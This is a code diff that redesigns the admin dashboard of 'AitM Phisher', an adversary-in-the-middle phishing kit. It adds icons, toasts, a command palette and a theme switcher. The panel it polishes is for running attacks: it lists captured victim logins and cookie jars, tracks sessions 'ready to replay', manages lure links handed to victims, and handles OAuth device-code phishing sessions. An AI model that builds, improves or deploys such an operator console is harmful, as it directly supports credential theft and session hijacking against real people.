+.toast .ic{width:30px;height:30px;border-radius:9px;display:grid;place-items:center;color:var(--brand);background:color-mix(in oklab,var(--brand) 14%,transparent)}
+.toast.ok .ic{color:var(--ok);background:color-mix(in oklab,var(--ok) 14%,transparent)}
+.toast.bad .ic{color:var(--bad);background:color-mix(in oklab,var(--bad) 14%,transparent)}
+.toast.warn .ic{color:var(--warn);background:color-mix(in oklab,var(--warn) 14%,transparent)}
+.toast .msg{font-size:13px} .toast .msg b{display:block;font-size:13px} .toast .msg span{color:var(--text-3);font-size:11.5px}
+.cmdk{position:fixed;inset:0;z-index:50;display:none;background:rgba(4,6,11,.55);backdrop-filter:blur(6px);padding-top:13vh}
+.cmdk.open{display:block}
+.cmdk .box{width:min(620px,94vw);margin:0 auto;background:var(--panel);border:1px solid var(--line-2);border-radius:var(--r-lg);box-shadow:var(--shadow-lg);overflow:hidden;animation:pop .24s cubic-bezier(.22,.61,.36,1)}
+.cmdk input{width:100%;border:0;border-bottom:1px solid var(--line);border-radius:0;background:transparent;padding:17px 20px;font-size:15px}
+.cmdk input:focus{box-shadow:none}
+.cmdk .res{max-height:52vh;overflow:auto;padding:8px}
+.cmdk .item{display:flex;align-items:center;gap:12px;padding:10px 13px;border-radius:10px;cursor:pointer;color:var(--text-2)}
+.cmdk .item .ic{color:var(--text-3)}
+.cmdk .item.active,.cmdk .item:hover{background:var(--panel-3);color:var(--text)}
+.cmdk .item .hint{margin-left:auto;font-size:11px;color:var(--text-3)}
+.cmdk .grp{font-size:10.5px;text-transform:uppercase;letter-spacing:.07em;color:var(--text-3);padding:9px 13px 4px;font-weight:700}
+@media(prefers-reduced-motion:reduce){*{animation-duration:.001ms!important;transition-duration:.001ms!important}}
+@media(max-width:900px){.app{grid-template-columns:1fr}.sidebar{position:fixed;z-index:15;height:100vh;transform:translateX(-100%);transition:transform .25s}.sidebar.open{transform:none}}
 </style></head>
 <body>
 <div class="app">
-  <aside>
-    <div class="brand">
-      <div class="logo">A</div>
-      <div><b>AitM Phisher</b><div class="sub">headless admin</div></div>
-    </div>
+  <aside class="sidebar" id="sidebar">
+    <div class="brand"><div class="logo">A</div><div><b>AitM Phisher</b><small>headless admin</small></div></div>
+    <div class="domain-chip"><span class="dot"></span><span class="t">${esc(setup.baseDomain)}</span></div>
+    <div class="nav-label">Workspace</div>
     <nav id="nav"></nav>
     <div class="side-foot">
-      <div id="footStatus">engine: <span class="dim">…</span></div>
-      <div style="margin-top:6px"><a href="https://${esc(setup.baseDomain)}/" target="_blank">open phish site ↗</a></div>
+      <div class="row"><span class="pill" id="pillEngine">…</span><span class="pill" id="pillReady">0 ready</span></div>
+      <div id="footInfo">uptime —</div>
+      <button class="themebtn" id="themeBtn"><span id="themeLabel">Dark</span><span class="ic" id="themeIcon"></span></button>
     </div>
   </aside>
   <main>
-    <header class="top">
-      <h1 id="viewTitle">Overview</h1>
-      <span class="pill" id="pillEngine">…</span>
-      <span class="pill ok" id="pillReady">0 ready</span>
+    <header class="topbar">
+      <button class="iconbtn" id="menuBtn" style="display:none"><span class="ic"></span></button>
+      <div><h1 id="viewTitle">Overview</h1><div class="sub" id="viewSub"></div></div>
       <div class="spacer"></div>
-      <input class="search" id="globalSearch" placeholder="search user / host / ip / id…">
-      <label class="chk" title="pause auto-refresh"><input type="checkbox" id="pauseChk"> pause</label>
-      <button class="btn ghost sm" id="refreshBtn">↻ refresh</button>
+      <label class="searchbox"><span class="ic" id="searchIc"></span><input id="globalSearch" placeholder="Search user, host, IP, id…"><span class="kbd">⌘K</span></label>
+      <button class="iconbtn" id="pauseBtn" title="Pause auto-refresh"><span class="ic"></span></button>
+      <button class="iconbtn" id="refreshBtn" title="Refresh"><span class="ic"></span></button>
+      <button class="avatar" id="avatarBtn" title="Credentials">AD</button>
     </header>
-    <div class="wrap" id="view"></div>
+    <div class="content"><div id="view" class="view"></div></div>
   </main>
 </div>
 
-<div class="drawer" id="drawer">
-  <div class="dh"><h3 id="drawerTitle">Session</h3><div class="spacer" style="flex:1"></div><button class="btn ghost sm" id="drawerClose">close</button></div>
-  <div class="db" id="drawerBody"></div>
-  <div class="df" id="drawerFoot"></div>
-</div>
+<div class="scrim" id="scrim"></div>
+<aside class="sheet" id="drawer">
+  <div class="sh"><div class="avatar-sm" id="drawerAv">--</div><div><div style="font-weight:650" id="drawerTitle">Session</div><div class="tiny dim" id="drawerSub">—</div></div><div class="spacer"></div><button class="iconbtn" id="drawerClose"><span class="ic"></span></button></div>
+  <div class="sb" id="drawerBody"></div>
+  <div class="sf" id="drawerFoot"></div>
+</aside>
 
-<div class="modal" id="modal"><div class="box" id="modalBox"></div></div>
-<div class="toast" id="toast"></div>
+<div class="modal-wrap" id="modal"><div class="modal" id="modalBox"></div></div>
+<div class="toasts" id="toasts"></div>
+<div class="cmdk" id="cmdk"><div class="box"><input id="cmdkInput" placeholder="Jump to…  (type a command, view, or user)"><div class="res" id="cmdkRes"></div></div></div>
 
 <script>
 (function () {
   var BOOT = ${JSON.stringify(boot).replace(/</g, '\\u003c')};
 
-  // ------------------------------------------------------------ utilities
+  // ---------------------------------------------------------------- icons
+  var P = {
+    overview:'<rect x="3" y="3" width="7.5" height="7.5" rx="2"/><rect x="13.5" y="3" width="7.5" height="7.5" rx="2"/><rect x="3" y="13.5" width="7.5" height="7.5" rx="2"/><rect x="13.5" y="13.5" width="7.5" height="7.5" rx="2"/>',
+    sessions:'<line x1="8.5" y1="6" x2="21" y2="6"/><line x1="8.5" y1="12" x2="21" y2="12"/><line x1="8.5" y1="18" x2="21" y2="18"/><circle cx="4" cy="6" r="1.3" fill="currentColor" stroke="none"/><circle cx="4" cy="12" r="1.3" fill="currentColor" stroke="none"/><circle cx="4" cy="18" r="1.3" fill="currentColor" stroke="none"/>',
+    lures:'<path d="M5 21V4"/><path d="M5 5h12l-2.2 3.8L17 12.6H5z"/>',
+    live:'<circle cx="12" cy="12" r="2.6"/><path d="M7.4 7.4a6.5 6.5 0 000 9.2"/><path d="M16.6 7.4a6.5 6.5 0 010 9.2"/><path d="M4.7 4.7a10.4 10.4 0 000 14.6"/><path d="M19.3 4.7a10.4 10.4 0 010 14.6"/>',
+    device:'<circle cx="8" cy="14.5" r="4.2"/><path d="M11 11.5l7-7 2.2 2.2-2 2 1.8 1.8-2 2-1.8-1.8"/>',
+    logs:'<path d="M6 3h8l4 4v14H6z"/><path d="M14 3v4h4"/><line x1="9" y1="12.5" x2="16" y2="12.5"/><line x1="9" y1="16.5" x2="14" y2="16.5"/>',
+    system:'<line x1="4" y1="7.5" x2="20" y2="7.5"/><circle cx="9.5" cy="7.5" r="2.2"/><line x1="4" y1="16.5" x2="20" y2="16.5"/><circle cx="15" cy="16.5" r="2.2"/>',
+    search:'<circle cx="11" cy="11" r="7"/><line x1="20.5" y1="20.5" x2="16.4" y2="16.4"/>',
+    refresh:'<path d="M20.5 11a8.5 8.5 0 10-2.6 6.2"/><path d="M20.5 4.5V11h-6.3"/>',
+    pause:'<line x1="9.5" y1="5" x2="9.5" y2="19"/><line x1="14.5" y1="5" x2="14.5" y2="19"/>',
+    play:'<path d="M7.5 5.2l11.5 6.8-11.5 6.8z"/>',
+    copy:'<rect x="9" y="9" width="11" height="11" rx="2.5"/><path d="M5.5 15V5.5A2 2 0 017.5 3.5H15"/>',
+    external:'<path d="M14 4h6v6"/><path d="M20 4l-9 9"/><path d="M18.5 14v4.5A1.5 1.5 0 0117 20H5.5A1.5 1.5 0 014 18.5V7A1.5 1.5 0 015.5 5.5H10"/>',
+    check:'<path d="M5 12.5l4.5 4.5L19 7"/>',
+    x:'<line x1="6" y1="6" x2="18" y2="18"/><line x1="18" y1="6" x2="6" y2="18"/>',
+    chevron:'<path d="M9.5 6l6 6-6 6"/>',
+    plus:'<line x1="12" y1="5" x2="12" y2="19"/><line x1="5" y1="12" x2="19" y2="12"/>',
+    shield:'<path d="M12 3l7 2.8v5.7c0 4-3 7-7 8.5-4-1.5-7-4.5-7-8.5V5.8z"/>',
+    globe:'<circle cx="12" cy="12" r="9"/><path d="M3 12h18"/><path d="M12 3c3 3.6 3 14.4 0 18-3-3.6-3-14.4 0-18z"/>',
+    cookie:'<circle cx="12" cy="12" r="9"/><circle cx="9" cy="10" r="1" fill="currentColor"/><circle cx="14" cy="13.5" r="1" fill="currentColor"/><circle cx="10" cy="15.5" r="1" fill="currentColor"/>',
+    key:'<circle cx="8" cy="14.5" r="4.2"/><path d="M11 11.5l7-7 2.2 2.2-2 2 1.8 1.8-2 2-1.8-1.8"/>',
+    download:'<path d="M12 4v11"/><path d="M7 10.5l5 5 5-5"/><path d="M5 20h14"/>',
+    terminal:'<rect x="3" y="4" width="18" height="16" rx="3"/><path d="M7.5 9.5l2.5 2.5-2.5 2.5"/><line x1="13" y1="15" x2="16.5" y2="15"/>',
+    braces:'<path d="M8.5 4C6.5 4 6.6 7 6.6 8s.2 4-2.1 4c2.3 0 2.1 3 2.1 4s.1 4 1.9 4"/><path d="M15.5 4c2 0 1.9 3 1.9 4s.2 4 2.1 4c-2.3 0-2.1 3-2.1 4s-.1 4-1.9 4"/>',
+    trash:'<path d="M4 7h16"/><path d="M9.5 7V4.8h5V7"/><path d="M6 7l1 13h10l1-13"/>',
+    bolt:'<path d="M13 2.5L4.5 13.5H11l-1 8 8.5-11H12z"/>',
+    sun:'<circle cx="12" cy="12" r="4"/><path d="M12 2.5v2M12 19.5v2M2.5 12h2M19.5 12h2M5.2 5.2l1.4 1.4M17.4 17.4l1.4 1.4M5.2 18.8l1.4-1.4M17.4 6.6l1.4-1.4"/>',
+    moon:'<path d="M20.5 14.5A8.5 8.5 0 019.5 3.5a8.5 8.5 0 1011 11z"/>',
+    user:'<circle cx="12" cy="8" r="3.6"/><path d="M5 20a7 7 0 0114 0"/>',
+    clock:'<circle cx="12" cy="12" r="9"/><path d="M12 7v5.2l3.2 2"/>',
+    filter:'<path d="M4 5h16l-6.2 7.2V19L10 17v-4.8z"/>',
+    wifi:'<path d="M4.5 10a12 12 0 0115 0"/><path d="M7.5 13.2a7.6 7.6 0 019 0"/><circle cx="12" cy="17" r="1.4" fill="currentColor"/>',
+    layers:'<path d="M12 3l9 5-9 5-9-5z"/><path d="M3.5 12.5L12 17l8.5-4.5"/>',
+    chart:'<path d="M4 20V5"/><path d="M4 20h16"/><rect x="7" y="12" width="3" height="5" rx="1"/><rect x="12" y="8" width="3" height="9" rx="1"/><rect x="17" y="10.5" width="3" height="6.5" rx="1"/>',
+    mail:'<rect x="3" y="5" width="18" height="14" rx="3"/><path d="M4.5 7.5l7.5 5.5 7.5-5.5"/>',
+    inbox:'<path d="M4 4h16v16H4z"/><path d="M4 13h4l1.5 3h5L16 13h4"/>'
+  };
+  function ic(n, s) { return '<svg class="i" viewBox="0 0 24 24" width="' + (s || 18) + '" height="' + (s || 18) + '" fill="none" stroke="currentColor" stroke-width="1.75" stroke-linecap="round" stroke-linejoin="round">' + (P[n] || '') + '</svg>'; }
+
+  // ---------------------------------------------------------------- utils
   var $ = function (s, r) { return (r || document).querySelector(s); };
   var $$ = function (s, r) { return Array.prototype.slice.call((r || document).querySelectorAll(s)); };
   function escx(s) { return String(s == null ? '' : s).replace(/[&<>"]/g, function (c) { return { '&': '&amp;', '<': '&lt;', '>': '&gt;', '"': '&quot;' }[c]; }); }
-  function rel(ms) {
-    if (!ms) return '—';
-    var d = Date.now() - Number(ms); if (d < 0) d = 0;
-    var s = Math.round(d / 1000);
-    if (s < 60) return s + 's ago';
-    var m = Math.round(s / 60); if (m < 60) return m + 'm ago';
-    var h = Math.round(m / 60); if (h < 48) return h + 'h ago';
-    return Math.round(h / 24) + 'd ago';
-  }
+  function b64(s) { try { return btoa(unescape(encodeURIComponent(s))); } catch (e) { return btoa(s); } }
+  function rel(ms) { if (!ms) return '—'; var d = Date.now() - Number(ms); if (d < 0) d = 0; var s = Math.round(d / 1000); if (s < 60) return s + 's'; var m = Math.round(s / 60); if (m < 60) return m + 'm'; var h = Math.round(m / 60); if (h < 48) return h + 'h'; return Math.round(h / 24) + 'd'; }
+  function relAgo(ms) { return ms ? rel(ms) + ' ago' : '—'; }
   function clock(ms) { if (!ms) return '—'; try { return new Date(Number(ms)).toISOString().replace('T', ' ').slice(0, 19); } catch (e) { return '—'; } }
-  function uptime() { var s = Math.round((Date.now() - BOOT.startedAt) / 1000); var d = Math.floor(s / 86400); var h = Math.floor((s % 86400) / 3600); var m = Math.floor((s % 3600) / 60); return (d ? d + 'd ' : '') + h + 'h ' + m + 'm'; }
+  function up() { var s = Math.round((Date.now() - BOOT.startedAt) / 1000); var d = Math.floor(s / 86400), h = Math.floor((s % 86400) / 3600), m = Math.floor((s % 3600) / 60); return (d ? d + 'd ' : '') + h + 'h ' + m + 'm'; }
+  function hue(str) { var h = 0; for (var i = 0; i < String(str).length; i++) h = (h * 31 + String(str).charCodeAt(i)) % 360; return h; }
+  function avatar(name, cls) { var t = String(name || '?').replace(/[^A-Za-z0-9]/g, '').slice(0, 2).toUpperCase() || '?'; var h = hue(name || t); return '<div class="' + (cls || 'avatar-sm') + '" style="background:linear-gradient(140deg,hsl(' + h + ' 70% 58%),hsl(' + ((h + 40) % 360) + ' 70% 48%))">' + escx(t) + '</div>'; }
+  function animate(el, to) { if (!el || !isFinite(to)) return; var from = Number(String(el.textContent).replace(/[^0-9]/g, '')) || 0; if (from === to) { return; } var t0 = performance.now(), dur = 420; function step(t) { var k = Math.min(1, (t - t0) / dur); var e = 1 - Math.pow(1 - k, 3); el.textContent = Math.round(from + (to - from) * e); if (k < 1) requestAnimationFrame(step); else el.textContent = to; } requestAnimationFrame(step); }
 
-  var toastEl = $('#toast'); var toastT;
-  function toast(msg, kind) {
-    toastEl.textContent = msg;
-    toastEl.style.borderLeftColor = kind === 'bad' ? 'var(--bad)' : kind === 'warn' ? 'var(--warn)' : 'var(--accent)';
-    toastEl.classList.add('show'); clearTimeout(toastT); toastT = setTimeout(function () { toastEl.classList.remove('show'); }, 4200);
+  var toastsEl = $('#toasts');
+  function toast(msg, kind, sub) {
+    var el = document.createElement('div'); el.className = 'toast ' + (kind || '');
+    var iconName = kind === 'bad' ? 'x' : kind === 'warn' ? 'shield' : kind === 'ok' ? 'check' : 'bolt';
+    el.innerHTML = '<div class="ic">' + ic(iconName, 16) + '</div><div class="msg"><b>' + escx(msg) + '</b>' + (sub ? '<span>' + escx(sub) + '</span>' : '') + '</div>';
+    toastsEl.appendChild(el);
+    setTimeout(function () { el.style.transition = 'opacity .3s,transform .3s'; el.style.opacity = '0'; el.style.transform = 'translateX(16px)'; setTimeout(function () { el.remove(); }, 320); }, 4200);
   }
   function copy(text, label) {
-    var done = function () { toast((label || 'copied') + ' ✓'); };
-    if (navigator.clipboard && navigator.clipboard.writeText) navigator.clipboard.writeText(text).then(done, function () { fallback(); });
-    else fallback();
-    function fallback() { var t = document.createElement('textarea'); t.value = text; document.body.appendChild(t); t.select(); try { document.execCommand('copy'); done(); } catch (e) { toast('copy failed', 'warn'); } document.body.removeChild(t); }
+    var done = function () { toast((label || 'Copied'), 'ok'); };
+    if (navigator.clipboard && navigator.clipboard.writeText) navigator.clipboard.writeText(text).then(done, fb); else fb();
+    function fb() { var t = document.createElement('textarea'); t.value = text; document.body.appendChild(t); t.select(); try { document.execCommand('copy'); done(); } catch (e) { toast('Copy failed', 'warn'); } document.body.removeChild(t); }
   }
-  function b64(s) { try { return btoa(unescape(encodeURIComponent(s))); } catch (e) { return btoa(s); } }
-  // Once the operator saves new credentials we remember them and send them on
-  // every request, so changing the password doesn't re-prompt the browser.
   function authHeader() { try { var a = localStorage.getItem('aitm_auth'); return a ? { Authorization: 'Basic ' + a } : {}; } catch (e) { return {}; } }
-  async function api(p, opt) {
-    opt = opt || {};
-    opt.headers = Object.assign({}, opt.headers || {}, authHeader());
-    var r = await fetch(p, opt);
-    var ct = r.headers.get('content-type') || '';
-    if (!r.ok) { var t = await r.text(); throw new Error(t || ('HTTP ' + r.status)); }
-    return ct.indexOf('json') >= 0 ? r.json() : r.text();
-  }
+  async function api(p, opt) { opt = opt || {}; opt.headers = Object.assign({}, opt.headers || {}, authHeader()); var r = await fetch(p, opt); var ct = r.headers.get('content-type') || ''; if (!r.ok) { var t = await r.text(); throw new Error(t || ('HTTP ' + r.status)); } return ct.indexOf('json') >= 0 ? r.json() : r.text(); }
 
-  // ------------------------------------------------------------ state
+  // ---------------------------------------------------------------- state
   var NAV = [
-    { id: 'overview', label: 'Overview', ic: '▤' },
-    { id: 'sessions', label: 'Sessions', ic: '☰' },
-    { id: 'lures', label: 'Lures', ic: '⚑' },
-    { id: 'live', label: 'Live viewers', ic: '◉' },
-    { id: 'devicecode', label: 'Device code', ic: '⌘' },
-    { id: 'logs', label: 'Request log', ic: '≣' },
-    { id: 'system', label: 'System', ic: '⚙' }
+    { id: 'overview', label: 'Overview', icon: 'overview', sub: 'Fleet at a glance' },
+    { id: 'sessions', label: 'Sessions', icon: 'sessions', sub: 'Captured logins and cookie jars' },
+    { id: 'lures', label: 'Lures', icon: 'lures', sub: 'Victim links you hand out' },
+    { id: 'live', label: 'Live viewers', icon: 'live', sub: 'AUTO-LIVE replay queue' },
+    { id: 'devicecode', label: 'Device code', icon: 'device', sub: 'OAuth device-flow sessions' },
+    { id: 'logs', label: 'Request log', icon: 'logs', sub: 'Proxied traffic, newest first' },
+    { id: 'system', label: 'System', icon: 'system', sub: 'Engine, certs and credentials' }
   ];
-  var TITLES = { overview: 'Overview', sessions: 'Sessions', lures: 'Lures', live: 'Live viewers', devicecode: 'Device code', logs: 'Request log', system: 'System' };
-
   var S = {
     view: (location.hash || '#/overview').slice(2) || 'overview',
     sessions: [], lures: [], logs: [], certs: [], phishlets: { loaded: [] }, dc: null, status: null, claims: [],
     f: { q: '', phishlet: '', ready: false, creds: false, sort: 'last_seen' },
-    paused: false,
+    paused: localStorage.getItem('aitm_pause') === '1',
     autoplay: localStorage.getItem('autoplay') === '1',
-    viewer: new URLSearchParams(location.search).get('viewer') || localStorage.getItem('aitm_viewer') || ''
+    viewer: new URLSearchParams(location.search).get('viewer') || localStorage.getItem('aitm_viewer') || '',
+    drawer: null, tab: 'overview'
   };
   if (!S.viewer) S.viewer = 'op-' + Math.random().toString(36).slice(2, 6);
   localStorage.setItem('aitm_viewer', S.viewer);
 
-  // ------------------------------------------------------------ nav + header
-  function renderNav() {
-    $('#nav').innerHTML = NAV.map(function (n) {
-      var cnt = n.id === 'sessions' ? S.sessions.length : n.id === 'lures' ? S.lures.length : 0;
-      return '<a href="#/' + n.id + '" data-nav="' + n.id + '" class="' + (S.view === n.id ? 'active' : '') + '">' +
-        '<span class="ic">' + n.ic + '</span>' + n.label + (cnt ? '<span class="n">' + cnt + '</span>' : '') + '</a>';
-    }).join('');
-  }
-  function setPills() {
-    var st = S.status || {};
-    var eng = $('#pillEngine');
-    if (!st.started) { eng.className = 'pill warn'; eng.textContent = 'engine: stopped'; }
-    else { eng.className = 'pill ok'; eng.textContent = 'engine: listening :' + st.httpsPort; }
-    $('#pillReady').textContent = (S.sessions.filter(function (s) { return s.ready; }).length) + ' ready';
-    var f = $('#footStatus');
-    f.innerHTML = 'domain <span class="mono">' + escx(BOOT.baseDomain) + '</span><br>uptime ' + uptime() + (st.dbKind ? '<br>db ' + escx(st.dbKind) : '');
+  (function theme(init) {
+    var t = localStorage.getItem('aitm_theme') || 'dark';
+    if (init) { document.documentElement.setAttribute('data-theme', t); return; }
+  })(true);
+  function setTheme(t) {
+    document.documentElement.setAttribute('data-theme', t);
+    localStorage.setItem('aitm_theme', t);
+    var lab = $('#themeLabel'); if (lab) lab.textContent = t === 'light' ? 'Light' : 'Dark';
+    var ti = $('#themeIcon'); if (ti) ti.innerHTML = ic(t === 'light' ? 'sun' : 'moon', 16);
   }
 
-  // ------------------------------------------------------------ views
-  function card(k, v, cls) { return '<div class="card"><div class="k">' + k + '</div><div class="v ' + (cls || '') + '">' + v + '</div></div>'; }
+  // ---------------------------------------------------------------- chrome
+  function renderChrome() {
+    var counts = { sessions: S.sessions.length, lures: S.lures.length };
+    var ready = S.sessions.filter(function (s) { return s.ready; }).length;
+    $('#nav').innerHTML = NAV.map(function (n) {
+      var cnt = n.id === 'sessions' ? counts.sessions : n.id === 'lures' ? counts.lures : 0;
+      return '<a href="#/' + n.id + '" data-nav="' + n.id + '" class="' + (S.view === n.id ? 'active' : '') + '">' + ic(n.icon, 17) + '<span>' + n.label + '</span>' + (cnt ? '<span class="n">' + cnt + '</span>' : '') + '</a>';
+    }).join('');
+    var st = S.status || {};
+    var eng = $('#pillEngine');
+    if (!st.started) { eng.className = 'pill warn'; eng.innerHTML = 'engine down'; }
+    else { eng.className = 'pill ok'; eng.innerHTML = '<span class="live-dot"></span>listening :' + st.httpsPort; }
+    $('#pillReady').className = 'pill' + (ready ? ' ok' : '');
+    $('#pillReady').textContent = ready + ' ready';
+    $('#footInfo').innerHTML = 'uptime <b>' + up() + '</b>' + (st.dbKind ? ' · db ' + escx(st.dbKind) : '');
+    $('#pauseBtn').className = 'iconbtn' + (S.paused ? ' on' : '');
+    $('#pauseBtn').innerHTML = '<span class="ic">' + ic(S.paused ? 'play' : 'pause', 16) + '</span>';
+    $('#avatarBtn').textContent = (BOOT.adminUser || 'admin').slice(0, 2).toUpperCase();
+  }
+
+  function head(title, sub, right) {
+    $('#viewTitle').textContent = title; $('#viewSub').textContent = sub || '';
+    return '';
+  }
+
+  // ---------------------------------------------------------------- views
+  function kpi(icon, lab, val, cls, sub) {
+    return '<div class="card kpi"><div class="top"><div class="lab">' + lab + '</div><div class="ic ' + (cls || '') + '">' + ic(icon, 17) + '</div></div><div class="val"' + (typeof val === 'number' ? ' data-count="' + val + '"' : '') + '>' + val + (sub || '') + '</div></div>';
+  }
 
   function filtered() {
     var q = S.f.q.toLowerCase();
@@ -431,320 +573,346 @@ function page() {
   }
 
   function viewOverview() {
-    var c = BOOT.counts; var st = S.status || {};
     var ready = S.sessions.filter(function (s) { return s.ready; });
-    var recent = S.sessions.slice().sort(function (a, b) { return b.last_seen - a.last_seen; }).slice(0, 8);
+    var recent = S.sessions.slice().sort(function (a, b) { return b.last_seen - a.last_seen; }).slice(0, 7);
+    var activity = S.logs.slice(0, 7);
     return '' +
-      '<div class="grid cards">' +
-        card('sessions', S.sessions.length) +
-        card('ready to replay', ready.length, ready.length ? 'ok' : 'dim') +
-        card('with creds', S.sessions.filter(function (s) { return s.hasCreds; }).length, c.creds ? 'ok' : 'dim') +
-        card('lures', S.lures.length) +
-        card('uptime', uptime()) +
-        (BOOT.domainExpiryDays !== null ? card('domain expiry', BOOT.domainExpiryDays + 'd', BOOT.domainExpiryDays <= 30 ? 'warn' : '') : '') +
+      '<div class="grid kpis">' +
+        kpi('sessions', 'Sessions', S.sessions.length) +
+        kpi('live', 'Ready to replay', ready.length, ready.length ? 'ok' : '') +
+        kpi('key', 'With credentials', S.sessions.filter(function (s) { return s.hasCreds; }).length, 'ok') +
+        kpi('lures', 'Active lures', S.lures.length) +
+        kpi('clock', 'Uptime', up()) +
+        (BOOT.domainExpiryDays !== null ? kpi('shield', 'Domain expiry', BOOT.domainExpiryDays + '<small>d</small>', BOOT.domainExpiryDays <= 30 ? 'warn' : '') : '') +
       '</div>' +
       '<div class="split">' +
-        '<section class="panel"><div class="ph"><h2>Recent sessions</h2><div class="spacer" style="flex:1"></div><button class="btn ghost sm" data-go="sessions">all →</button></div><div class="pb"><table><tbody>' +
+        '<section class="panel"><div class="ph">' + ic('sessions', 16) + '<h2>Recent sessions</h2><span class="spacer"></span><button class="btn ghost sm" data-go="sessions">View all' + ic('chevron', 14) + '</button></div><div class="pb"><table><tbody>' +
           (recent.length ? recent.map(function (s) {
-            return '<tr class="click" data-sid="' + escx(s.id) + '"><td class="mono">' + escx(s.short) + '</td><td>' + escx(s.host || s.ip || '—') + '</td><td>' + (s.ready ? '<span class="badge ready">READY</span>' : s.hasCreds ? '<span class="badge ok">creds</span>' : '<span class="dim">—</span>') + '</td><td class="dim mono">' + rel(s.last_seen) + '</td></tr>';
-          }).join('') : '<tr><td class="empty">no sessions yet — send a victim to <code>https://' + escx(BOOT.baseDomain) + '/?l=…</code></td></tr>') +
+            return '<tr class="click" data-sid="' + escx(s.id) + '"><td style="width:36px">' + avatar(s.host || s.ip || s.id, 'avatar-sm') + '</td><td><div>' + escx(s.host || s.ip || '—') + '</div><div class="tiny dim mono">' + escx(s.short) + '</div></td><td style="text-align:right">' + (s.ready ? '<span class="badge ready">READY</span>' : s.hasCreds ? '<span class="badge ok">creds</span>' : '<span class="badge dim">open</span>') + ' <span class="tiny dim">' + relAgo(s.last_seen) + '</span></td></tr>';
+          }).join('') : '<tr><td>' + emptyState('sessions', 'No sessions yet', 'Send a victim to <code>https://' + escx(BOOT.baseDomain) + '/?l=…</code>') + '</td></tr>') +
         '</tbody></table></div></section>' +
-        '<section class="panel"><div class="ph"><h2>Phishlets</h2></div><div class="pb"><table><thead><tr><th>name</th><th>hosts</th><th>base domain</th></tr></thead><tbody>' +
-          ((S.phishlets.loaded || []).length ? S.phishlets.loaded.map(function (p) { return '<tr><td>' + escx(p.name) + '</td><td>' + (p.hosts || []).length + '</td><td class="mono dim">' + escx(p.baseDomain) + '</td></tr>'; }).join('') : '<tr><td class="empty" colspan="3">no phishlets loaded</td></tr>') +
-        '</tbody></table></div></section>' +
+        '<section class="panel"><div class="ph">' + ic('chart', 16) + '<h2>Activity</h2></div><div class="pb" style="padding:8px 16px 14px">' +
+          (activity.length ? '<div style="display:flex;flex-direction:column;gap:2px">' + activity.map(function (r) {
+            var cl = r.status >= 500 ? 'bad' : r.status >= 400 ? 'warn' : 'dim';
+            return '<div style="display:flex;gap:10px;align-items:center;padding:6px 0;border-bottom:1px solid var(--line)"><span class="badge ' + cl + '">' + escx(r.status) + '</span><span class="mono tiny dim" style="flex:1;overflow:hidden;text-overflow:ellipsis;white-space:nowrap">' + escx(r.host) + escx(String(r.url || '').slice(0, 34)) + '</span><span class="tiny dim">' + relAgo(r.at) + '</span></div>';
+          }).join('') + '</div>' : '<div class="dim tiny">no traffic yet</div>') +
+        '</div></section>' +
       '</div>';
   }
+  function emptyState(icon, title, sub) { return '<div class="empty"><div class="ic">' + ic(icon, 22) + '</div><div><b>' + title + '</b></div><div class="tiny">' + sub + '</div></div>'; }
 
   function viewSessions() {
     var rows = filtered();
     var phs = Array.from(new Set(S.sessions.map(function (s) { return s.phishlet; })));
     return '' +
-      '<section class="panel"><div class="ph">' +
-        '<h2>Sessions</h2><span class="pill">' + rows.length + ' / ' + S.sessions.length + '</span>' +
-        '<div class="spacer" style="flex:1"></div>' +
-        '<select id="fPhish"><option value="">all phishlets</option>' + phs.map(function (p) { return '<option ' + (S.f.phishlet === p ? 'selected' : '') + '>' + escx(p) + '</option>'; }).join('') + '</select>' +
-        '<label class="chk"><input type="checkbox" id="fReady" ' + (S.f.ready ? 'checked' : '') + '> ready only</label>' +
-        '<label class="chk"><input type="checkbox" id="fCreds" ' + (S.f.creds ? 'checked' : '') + '> creds only</label>' +
-        '<select id="fSort"><option value="last_seen"' + (S.f.sort === 'last_seen' ? ' selected' : '') + '>newest</option><option value="creds_count"' + (S.f.sort === 'creds_count' ? ' selected' : '') + '>most creds</option><option value="cookie_count"' + (S.f.sort === 'cookie_count' ? ' selected' : '') + '>most cookies</option></select>' +
-      '</div><div class="pb scroll"><table><thead><tr><th>id</th><th>phishlet</th><th>user / host</th><th>ip</th><th>creds</th><th>cookies</th><th>status</th><th>last seen</th><th></th></tr></thead><tbody>' +
+      '<section class="panel"><div class="ph">' + ic('filter', 16) + '<h2>Sessions</h2><span class="pill">' + rows.length + ' of ' + S.sessions.length + '</span><span class="spacer"></span>' +
+        '<select id="fPhish"><option value="">All phishlets</option>' + phs.map(function (p) { return '<option ' + (S.f.phishlet === p ? 'selected' : '') + '>' + escx(p) + '</option>'; }).join('') + '</select>' +
+        '<label class="chk"><input type="checkbox" id="fReady" ' + (S.f.ready ? 'checked' : '') + '> Ready</label>' +
+        '<label class="chk"><input type="checkbox" id="fCreds" ' + (S.f.creds ? 'checked' : '') + '> Creds</label>' +
+        '<select id="fSort"><option value="last_seen"' + (S.f.sort === 'last_seen' ? ' selected' : '') + '>Newest</option><option value="creds_count"' + (S.f.sort === 'creds_count' ? ' selected' : '') + '>Most creds</option><option value="cookie_count"' + (S.f.sort === 'cookie_count' ? ' selected' : '') + '>Most cookies</option></select>' +
+      '</div><div class="pb scroll"><table><thead><tr><th></th><th>id</th><th>phishlet</th><th>user / host</th><th>ip</th><th>cookies</th><th>status</th><th>seen</th><th></th></tr></thead><tbody>' +
         (rows.length ? rows.map(function (s) {
           return '<tr class="click ' + (s.ready ? 'ready' : s.hasCreds ? 'creds' : '') + '" data-sid="' + escx(s.id) + '">' +
+            '<td style="width:36px">' + avatar(s.host || s.ip || s.id, 'avatar-sm') + '</td>' +
             '<td class="mono">' + escx(s.short) + (s.ready ? ' <span class="badge ready">READY</span>' : '') + '</td>' +
             '<td>' + escx(s.phishlet) + '</td>' +
             '<td>' + escx(s.host || '—') + '</td>' +
             '<td class="mono dim">' + escx(s.ip || '—') + '</td>' +
-            '<td>' + (s.hasCreds ? '<span class="badge ok">creds</span>' : '<span class="dim">—</span>') + '</td>' +
-            '<td class="mono">' + (s.cookie_count || 0) + '</td>' +
-            '<td>' + escx(s.status) + '</td>' +
-            '<td class="dim mono">' + rel(s.last_seen) + '</td>' +
-            '<td><button class="btn sm" data-live="' + escx(s.id) + '">Open live</button></td>' +
+            '<td class="mono tnum">' + (s.cookie_count || 0) + '</td>' +
+            '<td><span class="badge ' + (s.hasCreds ? 'ok' : 'dim') + '">' + escx(s.status) + '</span></td>' +
